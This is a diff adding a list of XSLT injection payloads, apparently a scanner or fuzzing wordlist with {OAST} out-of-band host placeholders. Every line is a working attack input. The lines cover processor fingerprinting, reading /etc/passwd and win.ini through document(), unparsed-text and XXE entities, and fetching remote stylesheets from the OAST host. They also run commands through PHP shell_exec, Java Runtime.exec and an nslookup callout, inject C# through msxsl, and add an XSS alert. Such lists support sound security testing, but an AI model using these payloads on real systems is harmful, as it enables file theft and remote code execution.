@@ -1,0 +1,35 @@
+<xsl:value-of select="system-property('xsl:version')" />
+<xsl:value-of select="system-property('xsl:vendor')" />
+<xsl:value-of select="system-property('xsl:vendor-url')" />
+<xsl:value-of select="system-property('xsl:product-name')" />
+<xsl:value-of select="system-property('xsl:product-version')" />
+<xsl:value-of select="7*7" />
+<xsl:value-of select="concat('xslt','zq')" />
+<xsl:value-of select="unparsed-text('/etc/passwd')" />
+<xsl:value-of select="document('/etc/passwd')" />
+<xsl:copy-of select="document('http://{OAST}/')" />
+<xsl:include href="http://{OAST}/x.xsl" />
+<xsl:import href="http://{OAST}/x.xsl" />
+<xsl:value-of select="php:function('phpversion')" />
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/">xslt<xsl:value-of select="7*7"/>zq</xsl:template></xsl:stylesheet>
+<?xml version="1.0" encoding="ISO-8859-1"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/">Version: <xsl:value-of select="system-property('xsl:version')" /><br />Vendor: <xsl:value-of select="system-property('xsl:vendor')" /><br />Vendor URL: <xsl:value-of select="system-property('xsl:vendor-url')" /><br /><xsl:if test="system-property('xsl:product-name')">Product Name: <xsl:value-of select="system-property('xsl:product-name')" /><br /></xsl:if><xsl:if test="system-property('xsl:product-version')">Product Version: <xsl:value-of select="system-property('xsl:product-version')" /><br /></xsl:if><xsl:if test="system-property('xsl:is-schema-aware')">Is Schema Aware: <xsl:value-of select="system-property('xsl:is-schema-aware')" /><br /></xsl:if></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><xsl:value-of select="system-property('xsl:vendor')"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="2.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><xsl:value-of select="unparsed-text('/etc/passwd','utf-8')"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><xsl:copy-of select="document('/etc/passwd')"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><xsl:copy-of select="document('file:///c:/windows/win.ini')"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><xsl:copy-of select="document('http://{OAST}/')"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:include href="http://{OAST}/x.xsl"/><xsl:template match="/"></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:import href="http://{OAST}/x.xsl"/><xsl:template match="/"></xsl:template></xsl:stylesheet>
+<?xml version="1.0"?><!DOCTYPE xsl:stylesheet [<!ENTITY ext SYSTEM "file:///etc/passwd">]><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/">&ext;</xsl:template></xsl:stylesheet>
+<?xml version="1.0"?><!DOCTYPE xsl:stylesheet [<!ENTITY ext SYSTEM "http://{OAST}/">]><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/">&ext;</xsl:template></xsl:stylesheet>
+<?xml version="1.0" encoding="utf-8"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl"><xsl:template match="/"><xsl:value-of select="php:function('phpversion')"/></xsl:template></xsl:stylesheet>
+<?xml version="1.0" encoding="utf-8"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl"><xsl:template match="/"><xsl:value-of select="php:function('file_get_contents','/etc/passwd')"/></xsl:template></xsl:stylesheet>
+<?xml version="1.0" encoding="utf-8"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl"><xsl:template match="/"><xsl:value-of select="php:function('shell_exec','id')"/></xsl:template></xsl:stylesheet>
+<?xml version="1.0" encoding="utf-8"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl"><xsl:template match="/"><xsl:value-of select="php:function('scandir','.')"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime" xmlns:ob="http://xml.apache.org/xalan/java/java.lang.Object"><xsl:template match="/"><xsl:variable name="rtobject" select="rt:getRuntime()"/><xsl:variable name="process" select="rt:exec($rtobject,'id')"/><xsl:value-of select="ob:toString($process)"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:java="http://saxon.sf.net/java-type"><xsl:template match="/"><xsl:value-of select="Runtime:exec(Runtime:getRuntime(),'nslookup {OAST}')" xmlns:Runtime="java:java.lang.Runtime"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:msxsl="urn:schemas-microsoft-com:xslt" xmlns:user="urn:zq"><msxsl:script language="C#" implements-prefix="user"><![CDATA[public string xml(){return System.Environment.MachineName;}]]></msxsl:script><xsl:template match="/"><xsl:value-of select="user:xml()"/></xsl:template></xsl:stylesheet>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><script>alert(1)</script></xsl:template></xsl:stylesheet>
+<?xml version="1.0"?><?xml-stylesheet type="text/xsl" href="http://{OAST}/x.xsl"?><zq/>
+<esi:include src="http://{OAST}/data.xml" stylesheet="http://{OAST}/x.xsl"></esi:include>
+<?xml version="1.0" encoding="UTF-8"?><html xsl:version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><body><xsl:value-of select="system-property('xsl:vendor')"/></body></html>
